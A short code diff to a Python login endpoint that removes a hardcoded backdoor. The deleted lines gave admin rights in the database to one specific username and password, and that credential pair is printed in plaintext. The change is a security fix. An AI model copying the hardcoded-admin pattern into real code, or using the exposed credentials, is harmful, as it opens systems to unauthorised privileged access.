@@ -192,11 +192,6 @@ async def login(credentials: UserLogin):
     if not user_doc or not verify_password(credentials.password, user_doc["password_hash"]):
         raise HTTPException(status_code=400, detail="Invalid credentials")
     
-    # Check for hardcoded admin
-    if credentials.username == "matheus1414131" and credentials.password == "1234Masatata*":
-        user_doc["is_admin"] = True
-        await db.users.update_one({"username": credentials.username}, {"$set": {"is_admin": True}})
-    
     user = User(**user_doc)
     token = create_access_token({"sub": user.id})
     return TokenResponse(access_token=token, user=user)
